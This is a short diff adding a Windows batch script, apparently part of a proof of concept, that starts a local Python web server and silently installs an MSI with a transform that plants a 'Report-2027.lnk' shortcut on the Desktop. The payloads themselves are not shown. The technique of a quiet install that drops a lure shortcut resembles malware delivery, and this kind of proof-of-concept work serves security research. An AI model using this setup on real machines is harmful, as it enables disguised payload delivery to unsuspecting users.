@@ -1,0 +1,6 @@
+@echo off
+echo [*] Starting web server...
+start "POC-WebServer" cmd /c "cd /d "%~dp0www" && python -m http.server 8000"
+timeout /t 2 /nobreak >nul
+echo [*] Installing MSI with transform (drops Report-2027.lnk to Desktop)...
+msiexec /i "%~dp0build\original.msi" TRANSFORMS="%~dp0build\transform.mst" ALLUSERS="" /q
